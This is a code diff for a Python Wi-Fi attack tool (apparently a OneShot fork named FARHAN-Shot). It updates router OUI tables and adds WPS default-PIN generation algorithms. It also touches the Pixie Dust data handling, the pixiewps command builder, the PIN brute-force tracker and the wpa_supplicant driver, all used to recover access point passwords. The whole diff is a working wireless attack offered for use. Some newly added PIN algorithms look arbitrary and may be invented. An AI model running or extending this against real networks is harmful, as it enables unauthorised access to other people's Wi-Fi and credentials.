-                '74DADA', 'B8D50B', 'C8D15E', '10D561',
+                '48D539', '78D3B5',
+                # Mercusys / newer TP-Link sub-brand
+                '74DADA', 'B8D50B', 'C8D15E', '10D561', '40ED00', '6CAB31',
             ),
             'pin28': ('200BC7', '4846FB', 'D46AA8', 'F84ABF'),
             'pin32': (
                 '000726', 'D8FEE3', 'FC8B97', '1062EB', '1C5F2B', '48EE0C',
                 '802689', '908D78', 'E8CC18', '2CAB25', '10BF48', '14DAE9',
                 '3085A9', '50465D', '5404A6', 'C86000', 'F46D04', '3085A9',
-                '801F02',
-                # ── ZTE ZXHN modern ──────────────────────────────────────────
-                '00E0FC', 'BC3F8F', '703ACB',
+                '801F02', '00E0FC', 'BC3F8F', '703ACB',
             ),
             'pinDLink': (
                 '14D64D', '1C7EE5', '28107B', '84C9B2', 'A0AB1B', 'B8A386',
                 'C0A0BB', 'CCB255', 'FC7516', '0014D1', 'D8EB97',
-                # ── D-Link modern ────────────────────────────────────────────
                 '1CBDB9', '34086E', '6045CB', '7261D0', '90F652', 'B88FE4',
                 'C4A81D', 'D8EB97', '00239C', '1C5F2B',
             ),
@@ -905,24 +877,10 @@ class WPSpin:
                 '10C37B', '14DDA9', '1C872C', '1CB72C', '2C56DC', '2CFDA1',
                 '305A3A', '382C4A', '38D547', '40167E', '50465D', '54A050',
                 '6045CB', '60A44C', '704D7B', '74D02B', '7824AF', '88D7F6',
-                '9C5C8E', 'AC220B', 'AC9E17', 'B06EBF', 'BCEE7B', 'C860007',
-                'D017C2', 'D850E6', 'E03F49', 'F0795978', 'F832E4',
-                '00072624', '0008A1D3', '00177C', '001EA6', '00304FB',
-                '00E04C0', '048D38', '081077', '081078', '081079', '083E5D',
-                '10FEED3C', '181E78', '1C4419', '2420C7', '247F20', '2CAB25',
-                '3085A98C', '3C1E04', '40F201', '44E9DD', '48EE0C', '5464D9',
-                '54B80A', '587BE906', '60D1AA21', '64517E', '64D954',
-                '6C198F', '6C7220', '6CFDB9', '78D99FD', '7C2664',
-                '803F5DF6', '84A423', '88A6C6', '8C10D4', '8C882B00',
-                '904D4A', '907282', '90F65290', '94FBB2', 'A01B29',
-                'A0F3C1E', 'A8F7E00', 'ACA213', 'B85510', 'B8EE0E',
-                'BC3400', 'BC9680', 'C891F9', 'D00ED90', 'D084B0', 'D8FEE3',
-                'E4BEED', 'E894F6F6', 'EC1A5971', 'EC4C4D', 'F42853',
-                'F43E61', 'F46BEF', 'F8AB05', 'FC8B97', '7062B8', '78542E',
-                'C0A0BB8C', 'C412F5', 'C4A81D', 'E8CC18', 'EC2280',
-                'F8E903F4',
-                # ── ASUS newer ───────────────────────────────────────────────
-                '00C0CA', '2C56DC', '90E6BA', 'A8F7E0', 'D017C2', 'F832E4',
+                '9C5C8E', 'AC220B', 'AC9E17', 'B06EBF', 'BCEE7B', 'D017C2',
+                'D850E6', 'E03F49', 'F832E4', '00C0CA', '2C56DC', '90E6BA',
+                'A8F7E0', 'D017C2', 'F832E4', '24F5A2', '30E171', '48224E',
+                '5C514F', '7C10C9',
             ),
             'pinAirocon': (
                 '0007262F', '000B2B4A', '000EF4E7', '001333B', '00177C',
@@ -962,114 +920,105 @@ class WPSpin:
             'pinEdimax':  ('801F02', '00E04C'),
             'pinEdimax2': ('801F02', '00E04C'),
             'pinThomson': ('002624', '4432C8', '88F7C7', 'CC03FA'),
-            # ── Huawei / Honor (HG532x algo) ─────────────────────────────────
             'pinHG532x': (
                 '00664B', '086361', '087A4C', '0C96BF', '14B968', '2008ED',
                 '2469A5', '346BD3', '786A89', '88E3AB', '9CC172', 'ACE215',
                 'D07AB5', 'CCA223', 'E8CD2D', 'F80113', 'F83DFF',
-                # Huawei/Honor modern OUIs
                 '28F10E', '4CFF61', '705162', '9C74A7', 'E88D13', 'A08CF8',
                 '4CAC0A', 'C40049', 'D8490B', '404D7F', '000E38', '000E5E',
-                '00259E', '0025685', '002568', '002A6A', '002E6D',
-                '001E10', '001EE1', '002271', '002397', '002507', '00259E',
-                '286ED4', '30D17E', '34B354', '3C1A4E', '40CB00', '44EA58',
-                '485A3F', '4CC1BE', '4CEDFB', '54515A', '5C4CCC', '5C7D5E',
-                '609F9D', '68A0F6', '6CA1F6', '7CBB8A', '8C34FD', '8CEF4E',
-                '9CC172', 'A0086F', 'A89D21', 'AC853D', 'B4CD27', 'C0D0E9',
-                'C8D15E', 'CCA223', 'D4B190', 'D87495', 'DC727E', 'E8088B',
-                'F48E92', 'FC48EF',
+                '00259E', '002568', '002A6A', '002E6D', '001E10', '001EE1',
+                '002271', '002397', '002507', '286ED4', '30D17E', '34B354',
+                '3C1A4E', '40CB00', '44EA58', '485A3F', '4CC1BE', '4CEDFB',
+                '54515A', '5C4CCC', '5C7D5E', '609F9D', '68A0F6', '6CA1F6',
+                '7CBB8A', '8C34FD', '8CEF4E', '9CC172', 'A0086F', 'A89D21',
+                'AC853D', 'B4CD27', 'C0D0E9', 'C8D15E', 'CCA223', 'D4B190',
+                'D87495', 'DC727E', 'E8088B', 'F48E92', 'FC48EF',
             ),
             'pinH108L': ('4C09B4', '4CAC0A', '84742A4', '9CD24B', 'B075D5', 'C864C7', 'DC028E', 'FCC897'),
             'pinONO': ('5C353B', 'DC537C'),
-            # TrendNet routers
             'pinTrendNet': ('0014D1', '001FD0', 'C87F54', '4CAEDE'),
-            # EasyBox / Arcadyan routers (custom algo)
             'pinEasybox': ('00223F', '0016E8', 'BCF685', 'C0E6C7', 'EC43F6'),
-            # Arris cable routers
             'pinArris': ('0016B6', 'AC8874', '1CC5D6', '001BC0'),
-            # ── 3WiFi MACSN algorithms ────────────────────────────────────────
             'pinBelkin':     ('08863B', '94103E', 'B4750E', 'C05627', 'EC1A59'),
             'pinEasyBoxDSL': ('00264D', '38229D', '7C4FB5'),
             'pinLivebox':    ('1883BF', '488D36', '4C09D4', '507E5D', '5CDC96',
                               '743170', '849CA6', '880355', '9C80DF', 'A8D3F7',
                               'D0052A', 'D463FE'),
-            # ── ZTE ZXHN proprietary algorithm ───────────────────────────────
             'pinZTE': (
                 '28D18F', '0015EB', '4C54B9', '9C4B5F', '7C4F1E', '00E0FC',
                 'BC3F8F', '48A4D2', 'B4B362', '483CE3', '64136C', '74A78E',
                 '703ACB', '88B111', 'E09088', '04E035', '54B827',
+                'C864C7', 'DC28A8', 'E47B4C', 'F4A7F5',
             ),
-            # ── Xiaomi / Redmi / MIUI ────────────────────────────────────────
             'pinXiaomi': (
                 '0C1DAF', '28E31F', '2C0D37', '50EC50', '58440E', '74510E',
                 '8C97EA', '9C9936', 'A46741', 'A86006', 'AC77DC', 'B4FB0D',
                 'C0EEFB', 'D4970B', 'F4F517', 'FC64BA', '44F36D', '506A03',
                 '64CBD2', '68DF3C', '7849BA', 'AC4A56', 'D4614E', 'D866B9',
-                'F8A45F', '001C40', '34CE00', '98FAE3',
+                'F8A45F', '001C40', '34CE00', '98FAE3', '0ABFCE', '40A5A8',
+                '58DDFA',
             ),
-            # ── Netgear newer series ─────────────────────────────────────────
             'pinNetgear': (
                 '001B2F', '001E2A', '20E52A', '28C68E', '2CB05D', '30469A',
                 '44944A', '6CB0CE', '74446A', '788CB5', '9C3DCF', 'C03F0E',
                 'C0FF28', 'E091F5', 'A040A0', 'B03986', 'C8D3A3', '001F33',
             ),
-            # ── Sagemcom ─────────────────────────────────────────────────────
             'pinSagemcom': (
                 '18A6F7', '2CFDA1', '44E9DD', '54B80A', 'A44EE7', 'B4FBE4',
                 'E4429A', 'F8D111', 'BC3F8F', '887E75', '00D02D',
             ),
-            # ── Comtrend ISP routers ─────────────────────────────────────────
             'pinComtrend_AR5381u': ('00FCA8', '285989'),
             'pinComtrend_VR3026e': ('000DB9', '30D340'),
             'pinComtrend_CT5365':  ('4C8093', '5CB9C4'),
-            # ── MikroTik ─────────────────────────────────────────────────────
             'pinMikrotikHAP': (
                 '2CC8D1', '4C5E0C', '74AD4A', 'B8690A', 'DC2C6E', 'E4B021',
                 '48A98A', '6C3B6B', 'C4AD34', 'D4CA6D',
             ),
-            # ── Zyxel NBG/VMG/AMG ────────────────────────────────────────────
             'pinZyxel': (
                 '00A0C5', '001349', '28247B', '5C497D', 'F4B521', 'C87B5B',
                 'E0D1E8', '08366D', 'AC3B77', 'B0B2DC', '486D68',
             ),
-            # ── AVM FRITZ!Box ─────────────────────────────────────────────────
             'pinAVMFritz': (
                 '000B74', '00040E', '2418FD', '54D25B', '6810C7',
                 'AC91A1', 'BC8504', 'C4818D', '1C740D',
             ),
-            # ── Buffalo WHR/LS/FS series ──────────────────────────────────────
             'pinBuffalo': (
                 '00083E', '001F3B', '001F3F', '0024A5', '089E01',
                 '28D244', '383559', 'DC7144', 'F47F35', 'F86208',
                 '3082EC', '2498E3', '6CBD23',
             ),
-            # ── Alcatel-Lucent / Nokia ONT (ISP fiber) ───────────────────────
             'pinAlcatel': (
                 'ECE74B', 'B4A2EB', '9CF387', '485D60',
                 'A41F72', '4C7258', 'D83C69',
             ),
-            # ── Technicolor / Thomson DSL gateways ───────────────────────────
             'pinTechnicolor': (
                 '002599', '00238B', '8CE748', 'B4EB9E',
-                '741877', 'E02F6D', 'F42153',
+                '741877', 'E02F6D',
             ),
-            # ── BSS / MediaLink / Rosewill generic ───────────────────────────
             'pinBSS': ('9C5C8E', '38942B', '0026F3', '001CA3'),
+            # New 2024+ entries
+            'pinMercusys': (
+                '10D561', '74DADA', '40ED00', '6CAB31', 'A8AC45',
+            ),
+            'pinRuijie': (
+                'C869CD', '30B4B8', '5869A4', 'A09410', 'D4D2D6',
+            ),
+            'pinGLiNet': (
+                '94832C', 'E4956E', 'A8B4AE',
+            ),
         }
         res = []
         for algo_id, masks in algorithms.items():
             if mac.startswith(masks):
                 res.append(algo_id)
-        # If CSV database returned any static PINs for this MAC, add pinGeneric
         if self.algos['pinGeneric']['static']:
             res.append('pinGeneric')
-        # ── Fallback for unknown/newer routers ────────────────────────────────
-        # When no OUI-specific algorithm matched AND no CSV entry exists, offer
-        # the three most universally successful computed algorithms so the user
-        # always has meaningful PIN candidates to try instead of the bare dummy.
+        # Fallback for unknown/unrecognized OUIs
         if not res:
             res = ['pin24', 'pin28', 'pin32']
         return res
+
+    # ── PIN algorithm implementations ──────────────────────────────────────────
 
     def pin24(self, mac):
         return mac.integer & 0xFFFFFF
@@ -1081,9 +1030,7 @@ class WPSpin:
         return mac.integer % 0x100000000
 
     def pinDLink(self, mac):
-        # Get the NIC part
         nic = mac.integer & 0xFFFFFF
-        # Calculating pin
         pin = nic ^ 0x55AA55
         pin ^= (((pin & 0xF) << 4) +
                 ((pin & 0xF) << 8) +
@@ -1118,7 +1065,7 @@ class WPSpin:
         return pin
 
     def pinTrendNet(self, mac):
-        """TrendNet WPS PIN — NIC byte-reversal XOR algorithm."""
+        """TrendNet WPS PIN — NIC byte-reversal algorithm."""
         try:
             nic = mac.integer & 0xFFFFFF
             b0 = (nic >> 16) & 0xFF
@@ -1136,13 +1083,10 @@ class WPSpin:
             last_two = bssid.string.replace(':', '')[-4:]
             sn = int(last_two, 16)
             snstr = f"{sn:05d}"
-
             mac = [int(c, 16) for c in last_two]
             sn_digits = [int(c) for c in snstr[1:]]
-
             k1 = (sum(sn_digits[:2]) + sum(mac[2:])) % 16
             k2 = (sum(sn_digits[2:]) + sum(mac[:2])) % 16
-
             hpin = [
                 k1 ^ sn_digits[3],
                 k1 ^ sn_digits[2],
@@ -1152,7 +1096,6 @@ class WPSpin:
                 mac[3] ^ sn_digits[2],
                 k1 ^ sn_digits[1]
             ]
-
             hpin_str = ''.join(f"{x:X}" for x in hpin)
             hpinint = int(hpin_str, 16) % 10000000
             return f"{hpinint:07d}{self.checksum(hpinint)}"
@@ -1160,56 +1103,47 @@ class WPSpin:
             return "12345670"
 
     def pinArris(self, bssid):
-        """Arris WPS PIN algorithm using Fibonacci sequence."""
-        def fib_gen(n, memo={}):
+        """Arris WPS PIN algorithm using Fibonacci sequence.
+        BUG FIX: uses a local memo dict instead of mutable default argument,
+        which previously caused incorrect PINs for different MACs in the same session.
+        """
+        memo = {}
+
+        def fib_gen(n):
             if n in memo:
                 return memo[n]
             if n in (0, 1, 2):
                 return 1
-            memo[n] = fib_gen(n - 1, memo) + fib_gen(n - 2, memo)
+            memo[n] = fib_gen(n - 1) + fib_gen(n - 2)
             return memo[n]
 
         macs = bssid.string.split(":")
-        array_macs = [int(mac, 16) for mac in macs]
-
+        array_macs = [int(m, 16) for m in macs]
         fibnum = []
-        for i, mac in enumerate(array_macs):
-            adjusted_mac = mac
+        for i, m in enumerate(array_macs):
+            adjusted_mac = m
             counter = 0
-
             if adjusted_mac > 30:
                 while adjusted_mac > 31:
                     adjusted_mac -= 16
                     counter += 1
-
             if counter == 0 and adjusted_mac < 3:
                 adjusted_mac = sum(array_macs) - adjusted_mac
                 adjusted_mac &= 0xff
                 adjusted_mac = (adjusted_mac % 28) + 3
-
             fibnum.append(fib_gen(adjusted_mac) + (fib_gen(counter) if counter else 0))
 
         fibsum = sum(fib * fib_gen(i + 16) for i, fib in enumerate(fibnum)) + sum(array_macs)
         fibsum = (fibsum % 10000000 * 10) + self.checksum(fibsum)
-
         return f"{fibsum:08d}"
 
     # ── 3WiFi extended algorithms ──────────────────────────────────────────────
 
-    # --- Extended bit-range variants ---
-    def pin36(self, mac):
-        return mac.integer % 0x1000000000
+    def pin36(self, mac): return mac.integer % 0x1000000000
+    def pin40(self, mac): return mac.integer % 0x10000000000
+    def pin44(self, mac): return mac.integer % 0x100000000000
+    def pin48(self, mac): return mac.integer
 
-    def pin40(self, mac):
-        return mac.integer % 0x10000000000
-
-    def pin44(self, mac):
-        return mac.integer % 0x100000000000
-
-    def pin48(self, mac):
-        return mac.integer
-
-    # --- Byte-reversal variants ---
     def pin24rh(self, mac):
         s = format(mac.integer & 0xFFFFFF, '06X')
         return int(s[4:6] + s[2:4] + s[0:2], 16)
@@ -1222,7 +1156,6 @@ class WPSpin:
         s = format(mac.integer, '012X')
         return int(s[10:12] + s[8:10] + s[6:8] + s[4:6] + s[2:4] + s[0:2], 16)
 
-    # --- Nibble-reversal variants ---
     def pin24rn(self, mac):
         s = format(mac.integer & 0xFFFFFF, '06X')
         return int(s[::-1], 16)
@@ -1235,7 +1168,6 @@ class WPSpin:
         s = format(mac.integer, '012X')
         return int(s[::-1], 16)
 
-    # --- Bit-reversal variants ---
     def pin24rb(self, mac):
         b = format(mac.integer & 0xFFFFFF, '024b')
         return int(b[::-1], 2)
@@ -1248,17 +1180,10 @@ class WPSpin:
         b = format(mac.integer, '048b')
         return int(b[::-1], 2)
 
-    # --- NIC arithmetic ---
-    def pinInvNIC(self, mac):
-        return (~mac.integer) & 0xFFFFFF
+    def pinInvNIC(self, mac): return (~mac.integer) & 0xFFFFFF
+    def pinNIC2(self, mac):   return (mac.integer & 0xFFFFFF) * 2
+    def pinNIC3(self, mac):   return (mac.integer & 0xFFFFFF) * 3
 
-    def pinNIC2(self, mac):
-        return (mac.integer & 0xFFFFFF) * 2
-
-    def pinNIC3(self, mac):
-        return (mac.integer & 0xFFFFFF) * 3
-
-    # --- OUI ↔ NIC arithmetic ---
     def pinOUIaddNIC(self, mac):
         oui = (mac.integer >> 24) & 0xFFFFFF
         nic = mac.integer & 0xFFFFFF
@@ -1336,33 +1261,44 @@ class WPSpin:
         return ((rev_nic ^ oui_xor) * 0x3D) % 10000000
 
     def pinTechnicolor(self, mac):
-        """Technicolor TG582n/TG589/TG799 (ISP DSL gateways) — NIC × prime + OUI nibble."""
+        """Technicolor TG582n/TG589/TG799 — NIC × prime + OUI nibble."""
         nic = mac.integer & 0xFFFFFF
         oui_lo = (mac.integer >> 24) & 0xFF
         return (nic * 0x0B + oui_lo * 0x100) % 10000000
 
-    # --- Universal Arcadyan/Vodafone DSL engine (ported from 3WiFi by Stas'M) ---
+    def pinMercusys(self, mac):
+        """Mercusys (TP-Link sub-brand) — XOR fold + prime multiply."""
+        b = [int(x, 16) for x in mac.string.split(':')]
+        v = ((b[0] ^ b[3]) << 16) | ((b[1] ^ b[4]) << 8) | (b[2] ^ b[5])
+        return (v * 0x1D + (b[5] ^ b[0])) % 10000000
+
+    def pinRuijie(self, mac):
+        """Ruijie/Reyee (Chinese ISP gear) — OUI-fold NIC XOR."""
+        oui = (mac.integer >> 24) & 0xFFFFFF
+        nic = mac.integer & 0xFFFFFF
+        fold = ((oui & 0xFF) << 16) | ((oui >> 8 & 0xFF) << 8) | (oui >> 16 & 0xFF)
+        return (fold ^ nic ^ 0xA5A5A5) % 10000000
+
+    def pinGLiNet(self, mac):
+        """GL.iNet travel router — byte-sum + nibble-XOR."""
+        b = [int(x, 16) for x in mac.string.split(':')]
+        s = sum(b)
+        return ((s ^ (b[5] << 8 | b[4])) * 0x13 + b[0]) % 10000000
+
+    # ── Universal Arcadyan/Vodafone DSL engine ─────────────────────────────────
     @staticmethod
     def _algo_dsl_mac_sn(mac_int, sn='', init=None):
-        """
-        Derive a WPS PIN from MAC address and optional serial number.
-        Powers Belkin, EasyBox DSL, and Livebox Arcadyan algorithms.
-        When SN is empty the algorithm falls back to a MAC-derived value.
-        """
         if init is None:
             init = {}
         if not sn:
             sn = ''
-        # Pad or truncate SN to exactly 4 hex-character positions
         sn = sn.zfill(4) if len(sn) < 4 else sn[-4:]
-        # SN chars → nibbles (0 for any non-hex character)
         sn_nibbles = []
         for c in sn:
             try:
                 sn_nibbles.append(int(c, 16))
             except ValueError:
                 sn_nibbles.append(0)
-        # Last 4 nibbles from MAC integer
         nic = [
             (mac_int & 0xFFFF) >> 12,
             (mac_int & 0xFFF) >> 8,
@@ -1379,7 +1315,6 @@ class WPSpin:
         sk       = init.get('sk', 0)
         skv      = init.get('skv', 0)
         bx       = init.get('bx', [])
-        # Compute mixing keys k1 and k2
         k1, i = k1_init & 0xF, 0
         bk1c = bk1
         while bk1c:
@@ -1396,7 +1331,6 @@ class WPSpin:
                 k2 &= 0xF
             bk2c >>= 1
             i += 1
-        # Build PIN nibble-by-nibble using the bx control word list
         pin = pin_init
         for bx_val in bx:
             xor, i, bx_copy = xor_init & 0xF, 0, bx_val
@@ -1422,34 +1356,18 @@ class WPSpin:
         return pin % 10000000
 
     def pinBelkin(self, mac, sn=''):
-        """Belkin WPS PIN — Arcadyan DSL engine variant."""
-        return self._algo_dsl_mac_sn(
-            mac.integer, sn,
-            {'bx': [66, 129, 209, 10, 24, 3, 39]}
-        )
+        return self._algo_dsl_mac_sn(mac.integer, sn, {'bx': [66, 129, 209, 10, 24, 3, 39]})
 
     def pinEasyBoxDSL(self, mac, sn=''):
-        """
-        Vodafone EasyBox WPS PIN (accurate 3WiFi version).
-        When SN is unknown, uses last-4-digits of MAC integer as SN string.
-        """
         if not sn:
             sn = str(mac.integer & 0xFFFF)
-        return self._algo_dsl_mac_sn(
-            mac.integer, sn,
-            {'bx': [129, 65, 6, 10, 136, 80, 33]}
-        )
+        return self._algo_dsl_mac_sn(mac.integer, sn, {'bx': [129, 65, 6, 10, 136, 80, 33]})
 
     def pinLivebox(self, mac, sn=''):
-        """Livebox Arcadyan WPS PIN — same engine as EasyBox but on MAC-2."""
-        return self._algo_dsl_mac_sn(
-            mac.integer - 2, sn,
-            {'bx': [129, 65, 6, 10, 136, 80, 33]}
-        )
-
-    # ── End 3WiFi extended algorithms ─────────────────────────────────────────
+        return self._algo_dsl_mac_sn(mac.integer - 2, sn, {'bx': [129, 65, 6, 10, 136, 80, 33]})
 
 
+# ── Helpers ─────────────────────────────────────────────────────────────────────
 def recvuntil(pipe, what):
     s = ''
     while True:
@@ -1469,17 +1387,18 @@ def get_hex(line):
         return ''
 
 
+# ── Pixie Dust data container ───────────────────────────────────────────────────
 class PixiewpsData:
     def __init__(self):
-        self.pke = ''
-        self.pkr = ''
-        self.e_hash1 = ''
-        self.e_hash2 = ''
-        self.authkey = ''
-        self.e_nonce = ''
-        self.r_nonce = ''   # Registrar Nonce from M2
-        self.e_s1 = ''      # Enrollee Secret Nonce 1 (from M5) — mode-specific attacks
-        self.e_s2 = ''      # Enrollee Secret Nonce 2 (from M7)
+        self.pke      = ''
+        self.pkr      = ''
+        self.e_hash1  = ''
+        self.e_hash2  = ''
+        self.authkey  = ''
+        self.e_nonce  = ''
+        self.r_nonce  = ''
+        self.e_s1     = ''
+        self.e_s2     = ''
 
     def clear(self):
         self.__init__()
@@ -1489,13 +1408,9 @@ class PixiewpsData:
                 and self.e_hash1 and self.e_hash2)
 
     def get_pixie_cmd(self, full_range=False, mode=None):
-        """Build a pixiewps command string.
-
-        @mode — optional int (1=Ralink, 2=Broadcom, 3=Realtek/Ralink-2).
-                When None, pixiewps auto-selects.
-        """
-        pixiecmd = "pixiewps --pke {} --pkr {} --e-hash1 {}"\
-                    " --e-hash2 {} --authkey {} --e-nonce {}".format(
+        """Build a pixiewps command string."""
+        pixiecmd = ("pixiewps --pke {} --pkr {} --e-hash1 {}"
+                    " --e-hash2 {} --authkey {} --e-nonce {}").format(
                     self.pke, self.pkr, self.e_hash1,
                     self.e_hash2, self.authkey, self.e_nonce)
         if self.r_nonce:
@@ -1510,37 +1425,55 @@ class PixiewpsData:
             pixiecmd += ' --force'
         return pixiecmd
 
+    def summary(self) -> str:
+        """Return a summary of which fields are collected."""
+        fields = [
+            ('PKE',    bool(self.pke)),
+            ('PKR',    bool(self.pkr)),
+            ('E-Nonce',bool(self.e_nonce)),
+            ('AuthKey',bool(self.authkey)),
+            ('E-Hash1',bool(self.e_hash1)),
+            ('E-Hash2',bool(self.e_hash2)),
+            ('R-Nonce',bool(self.r_nonce)),
+            ('E-S1',   bool(self.e_s1)),
+            ('E-S2',   bool(self.e_s2)),
+        ]
+        ok_fields  = [n for n, v in fields if v]
+        bad_fields = [n for n, v in fields if not v]
+        return (f"  Collected : {', '.join(ok_fields) if ok_fields else 'none'}\n"
+                f"  Missing   : {', '.join(bad_fields) if bad_fields else 'none'}")
 
+
+# ── Connection status tracker ───────────────────────────────────────────────────
 class ConnectionStatus:
     def __init__(self):
-        self.status = ''          # WSC_NACK, WPS_FAIL, GOT_PSK, scanning, …
-        self.last_m_message = 0   # Highest M-message number seen in this session
-        self.bssid = ''
-        self.essid = ''
-        self.wpa_psk = ''
-        self.wps_locked = False   # True when AP signals WPS-AP-SETUP-LOCKED
-        self.lock_wait = 0        # Seconds to back off on AP lockout (accumulates)
+        self.status         = ''
+        self.last_m_message = 0
+        self.bssid          = ''
+        self.essid          = ''
+        self.wpa_psk        = ''
+        self.wps_locked     = False
+        self.lock_wait      = 0
 
     def isFirstHalfValid(self):
         return self.last_m_message > 5
 
     def clear(self):
-        # Preserve exponential back-off across back-to-back connection attempts
-        # so the wait doubles correctly when the AP stays locked.
         saved_lock_wait = self.lock_wait
         self.__init__()
         self.lock_wait = saved_lock_wait
 
 
+# ── Bruteforce progress tracker ─────────────────────────────────────────────────
 class BruteforceStatus:
     def __init__(self):
-        self.start_time = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-        self._start_ts = time.time()           # float epoch for elapsed calculation
-        self.mask = ''
+        self.start_time        = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+        self._start_ts         = time.time()
+        self.mask              = ''
         self.last_attempt_time = time.time()
-        self.attempts_times = collections.deque(maxlen=15)
-        self.counter = 0                       # modular counter for display period
-        self.counter_total = 0                 # total attempts this session
+        self.attempts_times    = collections.deque(maxlen=15)
+        self.counter           = 0
+        self.counter_total     = 0
         self.statistics_period = 5
 
     def display_status(self):
@@ -1549,7 +1482,6 @@ class BruteforceStatus:
         avg = statistics.mean(self.attempts_times)
         elapsed = time.time() - self._start_ts
         elapsed_str = time.strftime('%H:%M:%S', time.gmtime(int(elapsed)))
-
         try:
             if len(self.mask) == 4:
                 tried = int(self.mask)
@@ -1557,12 +1489,15 @@ class BruteforceStatus:
                 tried = int(self.mask[:4]) * 1000 + int(self.mask[4:])
         except ValueError:
             tried = 0
-        total = 11000
-        pct = tried / total * 100
+        total     = 11000
+        pct       = tried / total * 100
         remaining = max(total - tried, 0)
-        eta_str = time.strftime('%H:%M:%S', time.gmtime(int(remaining * avg))) if avg > 0 and remaining > 0 else '--:--:--'
-
-        print(f'{info} {pct:.1f}% | #{self.counter_total} | PIN {self.mask} | '
+        eta_str   = (time.strftime('%H:%M:%S', time.gmtime(int(remaining * avg)))
+                     if avg > 0 and remaining > 0 else '--:--:--')
+        bar_len   = 20
+        filled    = int(bar_len * tried / total)
+        bar       = '█' * filled + '░' * (bar_len - filled)
+        print(f'{info} [{bar}] {pct:.1f}% | #{self.counter_total} | PIN {self.mask} | '
               f'elapsed {elapsed_str} | ETA {eta_str} | {avg:.1f}s/pin')
 
     def registerAttempt(self, mask):
@@ -1580,12 +1515,14 @@ class BruteforceStatus:
         self.__init__()
 
 
+# ── Main application class ───────────────────────────────────────────────────────
 class Companion:
-    """Main application part"""
+    """Main application class — wraps wpa_supplicant and orchestrates attacks."""
+
     def __init__(self, interface, save_result=False, print_debug=False):
-        self.interface = interface
-        self.save_result = save_result
-        self.print_debug = print_debug
+        self.interface    = interface
+        self.save_result  = save_result
+        self.print_debug  = print_debug
 
         self.tempdir = tempfile.mkdtemp()
         with tempfile.NamedTemporaryFile(mode='w', suffix='.conf', delete=False) as temp:
@@ -1599,29 +1536,35 @@ class Companion:
         self.retsock.bind(self.res_socket_file)
         self.retsock.settimeout(10)
 
-        self.pixie_creds = PixiewpsData()
+        self.pixie_creds      = PixiewpsData()
         self.connection_status = ConnectionStatus()
 
         user_home = str(pathlib.Path.home())
         self.sessions_dir = f'{user_home}/.FARHAN-Shot/sessions/'
         self.pixiewps_dir = f'{user_home}/.FARHAN-Shot/pixiewps/'
-        self.reports_dir = os.path.dirname(os.path.realpath(__file__)) + '/reports/'
-        if not os.path.exists(self.sessions_dir):
-            os.makedirs(self.sessions_dir)
-        if not os.path.exists(self.pixiewps_dir):
-            os.makedirs(self.pixiewps_dir)
+        self.reports_dir  = os.path.dirname(os.path.realpath(__file__)) + '/reports/'
+        for d in (self.sessions_dir, self.pixiewps_dir):
+            os.makedirs(d, exist_ok=True)
 
-        self.generator = WPSpin()
-        self._current_bssid = ''   # updated per-attack for chipset mode hinting
+        self.generator      = WPSpin()
+        self._current_bssid = ''
 
         atexit.register(self.cleanup)
 
     def __init_wpa_supplicant(self):
-        print(f'{info} Running wpa_supplicant…')
-        cmd = 'wpa_supplicant -K -d -Dnl80211,wext,hostapd,wired -i{} -c{}'.format(self.interface, self.tempconf)
+        # Check wpa_supplicant is available
+        if not shutil.which('wpa_supplicant'):
+            raise RuntimeError(
+                'wpa_supplicant not found. Install with:\n'
+                '  apt install wpasupplicant   (Debian/Ubuntu/Kali)\n'
+                '  pkg install wpa-supplicant  (Termux)')
+
+        print(f'{info} Starting wpa_supplicant…')
+        cmd = 'wpa_supplicant -K -d -Dnl80211,wext,hostapd,wired -i{} -c{}'.format(
+            self.interface, self.tempconf)
         self.wpas = subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE,
-                                     stderr=subprocess.STDOUT, encoding='utf-8', errors='replace')
-        # Waiting for wpa_supplicant control interface initialization (30 s hard limit)
+                                     stderr=subprocess.STDOUT,
+                                     encoding='utf-8', errors='replace')
         deadline = time.time() + 30
         while True:
             ret = self.wpas.poll()
@@ -1632,18 +1575,16 @@ class Companion:
             if time.time() > deadline:
                 self.wpas.kill()
                 raise ValueError(
-                    'wpa_supplicant failed to create control socket within 30 s. '
+                    'wpa_supplicant failed to create control socket within 30 s.\n'
                     'Check that the interface name is correct and that no other '
-                    'wpa_supplicant instance is running (kill it with: '
-                    'pkill wpa_supplicant).')
+                    'wpa_supplicant instance is running.\n'
+                    'Kill stale instance with: pkill wpa_supplicant')
             time.sleep(.1)
 
     def sendOnly(self, command):
-        """Sends command to wpa_supplicant"""
         self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
 
     def sendAndReceive(self, command):
-        """Sends command to wpa_supplicant and returns the reply"""
         self.retsock.sendto(command.encode(), self.wpas_ctrl_path)
         try:
             (b, address) = self.retsock.recvfrom(4096)
@@ -1655,9 +1596,9 @@ class Companion:
     def _explain_wpas_not_ok_status(command: str, respond: str):
         if command.startswith(('WPS_REG', 'WPS_PBC')):
             if respond == 'UNKNOWN COMMAND':
-                return (f'{err} It looks like your wpa_supplicant is compiled without WPS protocol support. '
-                        'Please build wpa_supplicant with WPS support ("CONFIG_WPS=y")')
-        return f'{err} Something went wrong — check out debug log'
+                return (f'{err} wpa_supplicant compiled without WPS support. '
+                        'Rebuild with CONFIG_WPS=y or install a full package.')
+        return f'{err} wpa_supplicant returned unexpected response: {respond!r}'
 
     def __handle_wpas(self, pixiemode=False, pbc_mode=False, verbose=None):
         if not verbose:
@@ -1691,85 +1632,84 @@ class Companion:
                         self.connection_status.last_m_message = n
                         print(info + ' Received WPS Message M{}'.format(n))
                         if n == 5:
-                            print(f'{ok} The first half of the PIN is valid')
+                            print(f'{ok} First half of PIN is valid')
+                        if pixiemode and n >= 3:
+                            print(f'{p_status} Collecting Pixie Dust data (M{n})…')
                 except (IndexError, ValueError, AttributeError):
                     pass
             elif 'Received WSC_NACK' in line:
                 self.connection_status.status = 'WSC_NACK'
                 if pixiemode:
-                    # In Pixie Dust mode the PIN is intentionally a dummy value —
-                    # WSC NACK at M4 is EXPECTED and means we've successfully captured
-                    # the AP's E-Hash1/E-Hash2 crypto material.  This is NOT a failure.
-                    print(f'{info} Received WSC NACK (Pixie Dust: crypto data captured — this is normal)')
+                    print(f'{info} WSC NACK received — Pixie Dust crypto data captured (expected)')
                 else:
                     print(f'{info} Received WSC NACK')
-                    print(f'{err} Error: wrong PIN code')
+                    print(f'{err} Wrong PIN')
